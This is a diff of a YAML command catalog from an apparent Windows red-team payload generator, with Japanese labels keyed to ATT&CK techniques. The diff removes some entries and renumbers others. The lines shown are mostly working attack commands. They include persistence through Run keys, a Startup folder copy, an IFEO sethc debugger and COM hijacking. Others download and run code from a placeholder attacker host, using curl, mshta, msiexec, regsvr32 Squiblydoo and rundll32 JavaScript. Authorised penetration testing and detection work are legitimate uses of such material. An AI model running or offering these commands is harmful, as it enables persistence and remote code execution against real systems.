@@ -1,13 +1,14 @@
 # Payload Generator v0.4.0 — 表示payloadコマンド類（表示データ正本・実コマンド見本・Windows専用）
 # 正データ: src/data/payload-commands.yaml（表示内容の編集元）
 # 参照データ: src/data/attack-catalog.json（技法ID・英語名・日本語名の照合元）
-# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 126エントリ / 260見本
+# 収録: 18フェーズのうち見本あり15フェーズ（3〜17） / 121エントリ / 251見本
 # ビルド: python3 tools/package.py（dist/site/index.html を生成・検証）
 # 形式: YAML (PyYAML 6.0.1 の SafeLoader で参照・requirements.txt に記載)
 # 技法の表示名は attack-catalog.json の名称を優先し、ja名はカタログから ID で参照する。
 # technique_name は attack-catalog.json の Enterprise 英語名と完全一致させる（ビルドで検証）。
 # ラベル接頭辞: 【高リスク】重大な影響・検知対象、【要管理者】管理者権限前提、【非推奨】旧式・高検知、【ROE必須】事前承認必須、
 #   【要確認】環境・バージョン・ツール依存で未確認。フェーズ17 Impactは注記のみでコマンド例を載せない。
+
 
 
 
@@ -331,19 +332,11 @@ entries:
         label: utilmanのIFEO登録確認
         text: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\utilman.exe"
   - phase: 6
-    technique: T1546.009
-    technique_name: AppCert DLLs
-    samples:
-      - type: cmd
-        id: 06-18
-        label: 【高リスク】AppCertDLLsへDLL登録
-        text: reg add "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\AppCertDLLs" /v product /d "C:\Windows\Temp\product.dll" /f
-  - phase: 6
     technique: T1546.012
     technique_name: Image File Execution Options Injection
     samples:
       - type: cmd
-        id: 06-19
+        id: 06-18
         label: 【高リスク】IFEOでsethcにデバッガー登録
         text: reg add "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe" /v Debugger /d "C:\Windows\Temp\product.exe" /f
   - phase: 6
@@ -351,11 +344,11 @@ entries:
     technique_name: PowerShell Profile
     samples:
       - type: cmd
-        id: 06-20
+        id: 06-19
         label: 【高リスク】PowerShellプロファイルへ追記
         text: powershell.exe -nop -c "New-Item -ItemType Directory -Force -Path (Split-Path $PROFILE) | Out-Null; Add-Content -Path $PROFILE -Value 'Start-Process C:\Windows\Temp\product.exe'"
       - type: note
-        id: 06-21
+        id: 06-20
         label: PowerShellプロファイル永続化の前提
         text: PowerShellプロファイルは通常 %USERPROFILE%\Documents\WindowsPowerShell\profile.ps1 などに置かれ、PowerShell起動時に読み込まれる。-NoProfile 指定時は読み込まれないため、検証では対象ユーザーとプロファイルパスを確認し、既存内容をバックアップして検証後に追記行を削除する。
   - phase: 6
@@ -363,11 +356,11 @@ entries:
     technique_name: Component Object Model Hijacking
     samples:
       - type: cmd
-        id: 06-22
+        id: 06-21
         label: 【高リスク】COM CLSIDハイジャック登録（置換必須）
         text: reg add "HKCU\Software\Classes\CLSID\<CLSID>\InprocServer32" /ve /d "C:\Windows\Temp\product.dll" /f
       - type: note
-        id: 06-23
+        id: 06-22
         label: COMハイジャック検証の前提
         text: COMハイジャックは、対象プロセスが読み込むCLSIDのInprocServer32をHKCU側で上書きし、正規DLLの代わりに任意DLLを読み込ませる。HKCU\Software\Classes\CLSIDの既存キーとプロセス起動時の読み込みを確認し、検証後は作成したキーを削除して元の動作を確認する。
   - phase: 6
@@ -375,39 +368,27 @@ entries:
     technique_name: Registry Run Keys / Startup Folder
     samples:
       - type: cmd
-        id: 06-24
+        id: 06-23
         label: HKCU Run登録
         text: reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-25
+        id: 06-24
         label: 【高リスク】HKLM Runキー登録（要管理者）
         text: reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-26
+        id: 06-25
         label: RunOnce登録
         text: reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce" /v ProductSync /t REG_SZ /d "C:\Windows\Temp\product.exe" /f
       - type: cmd
-        id: 06-27
+        id: 06-26
         label: スタートアップフォルダへ配置
         text: copy /y "%TEMP%\product.exe" "%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup\"
-  - phase: 6
-    technique: T1547.004
-    technique_name: Winlogon Helper DLL
-    samples:
-      - type: cmd
-        id: 06-28
-        label: 【高リスク】Winlogon Userinitへ追記（要管理者）
-        text: reg add "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Userinit /t REG_SZ /d "C:\Windows\system32\userinit.exe,C:\Windows\Temp\product.exe" /f
-      - type: note
-        id: 06-29
-        label: 【ROE必須】Winlogonヘルパー改変の前提
-        text: WinlogonのUserinitやShellの値はログオン時に実行され、改変を誤るとログオン不能になる。検証前に現在値をreg queryで記録し、Userinitは末尾カンマ区切りで追記、検証後は元の値へ即時復元する。OS更新で既定値が変わるため値の確認を必須とする。
   - phase: 6
     technique: T1547.009
     technique_name: Shortcut Modification
     samples:
       - type: note
-        id: 06-30
+        id: 06-27
         label: 既存.lnkのリンク先差し替え
         text: '既存のショートカット（.lnk）のTargetPathを実行ファイルへ変更する。例: $s=New-Object -ComObject WScript.Shell; $l=$s.CreateShortcut(''C:\Users\Public\Desktop\app.lnk''); $l.TargetPath=''C:\Windows\Temp\product.exe''; $l.Save()。利用者の起動時に実行されるため、検証後は元のTargetPathへ戻す。'
   - phase: 7
@@ -1072,10 +1053,6 @@ entries:
         text: powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\Windows\Temp\task.ps1
       - type: note
         id: 12-04
-        label: 【非推奨】PowerShell 2.0ダウングレード
-        text: powershell.exe -Version 2 で旧エンジンを起動する手法。Windows 11/Server 2025ではPowerShell 2.0エンジンが既定で無効・削除されており利用できない。検証では機能の有無を確認し、現行の代替手法を検討する。
-      - type: note
-        id: 12-05
         label: 【高リスク】AMSIバイパス検証
         text: AMSIはスクリプト内容を実行前に検査する仕組み。バイパスはAMSIプロバイダーの無効化やメモリパッチ等の手法があるが、Defender/EDRで高検知となる。検証では検知有無の確認に留め、具体的なバイパスコードは環境・製品依存のため本データには含めない。
   - phase: 12
@@ -1083,19 +1060,19 @@ entries:
     technique_name: Windows Command Shell
     samples:
       - type: cmd
-        id: 12-06
+        id: 12-05
         label: 配置済み実行ファイルの起動
         text: cmd.exe /c "%TEMP%\product.exe"
       - type: cmd
-        id: 12-07
+        id: 12-06
         label: バッチファイルの起動
         text: cmd.exe /c "%TEMP%\run.bat"
       - type: cmd
-        id: 12-08
+        id: 12-07
         label: ダウンロードと実行の連鎖
         text: cmd.exe /c "curl.exe -sSL -o %TEMP%\product.exe http://{{LHOST}}:{{LPORT}}/product.exe && %TEMP%\product.exe"
       - type: cmd
-        id: 12-09
+        id: 12-08
         label: バックグラウンドで起動
         text: cmd.exe /c start /b "" "%TEMP%\product.exe"
   - phase: 12
@@ -1103,7 +1080,7 @@ entries:
     technique_name: MSBuild
     samples:
       - type: cmd
-        id: 12-10
+        id: 12-09
         label: MSBuildでプロジェクトを実行
         text: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe C:\Windows\Temp\product.proj
   - phase: 12
@@ -1111,27 +1088,15 @@ entries:
     technique_name: Indirect Command Execution
     samples:
       - type: cmd
-        id: 12-11
+        id: 12-10
         label: forfilesで@pathを使って実行
         text: forfiles /p "%TEMP%" /m product.exe /c "cmd /c @path"
-      - type: note
-        id: 12-12
-        label: 【要確認】pcalua経由の実行
-        text: pcalua.exeはProgram Compatibility Assistantの旧コンポーネントで、環境により存在しない（標準はSystem32配下）。存在確認後、pcalua.exe -a %TEMP%\product.exe で起動を試す。Windows 10/11では機能更新で挙動が変わるため要検証。
-  - phase: 12
-    technique: T1218.003
-    technique_name: CMSTP
-    samples:
-      - type: cmd
-        id: 12-13
-        label: 【非推奨】CMSTPでINFをサイレント実行
-        text: cmstp.exe /ni /s C:\Windows\Temp\product.inf
   - phase: 12
     technique: T1218.004
     technique_name: InstallUtil
     samples:
       - type: cmd
-        id: 12-14
+        id: 12-11
         label: InstallUtilで.NETアセンブリを実行
         text: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe %TEMP%\product.exe
   - phase: 12
@@ -1139,7 +1104,7 @@ entries:
     technique_name: Mshta
     samples:
       - type: cmd
-        id: 12-15
+        id: 12-12
         label: 【非推奨】mshtaでリモートHTAを実行
         text: mshta.exe http://{{LHOST}}:{{LPORT}}/page.hta
   - phase: 12
@@ -1147,35 +1112,15 @@ entries:
     technique_name: Msiexec
     samples:
       - type: cmd
-        id: 12-16
+        id: 12-13
         label: msiexecでリモートMSIを実行
         text: msiexec.exe /quiet /qn /i http://{{LHOST}}:{{LPORT}}/product.msi
-  - phase: 12
-    technique: T1218.008
-    technique_name: Odbcconf
-    samples:
-      - type: cmd
-        id: 12-17
-        label: 【非推奨】OdbcconfでDLLを登録
-        text: odbcconf.exe /S /A {REGSVR "C:\Windows\Temp\product.dll"}
-  - phase: 12
-    technique: T1218.009
-    technique_name: Regsvcs/Regasm
-    samples:
-      - type: cmd
-        id: 12-18
-        label: 【非推奨】Regasmで.NET DLLを登録
-        text: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regasm.exe C:\Windows\Temp\product.dll
-      - type: cmd
-        id: 12-19
-        label: 【非推奨】Regsvcsで.NET DLLを登録
-        text: C:\Windows\Microsoft.NET\Framework64\v4.0.30319\regsvcs.exe C:\Windows\Temp\product.dll
   - phase: 12
     technique: T1218.010
     technique_name: Regsvr32
     samples:
       - type: cmd
-        id: 12-20
+        id: 12-14
         label: 【非推奨】regsvr32 Squiblydoo
         text: regsvr32.exe /s /n /u /i:http://{{LHOST}}:{{LPORT}}/task.sct scrobj.dll
   - phase: 12
@@ -1183,7 +1128,7 @@ entries:
     technique_name: Rundll32
     samples:
       - type: cmd
-        id: 12-21
+        id: 12-15
         label: 【非推奨】rundll32でJavaScript実行
         text: rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();new ActiveXObject("WScript.Shell").Run("cmd.exe /c %TEMP%\\product.exe")
   - phase: 13
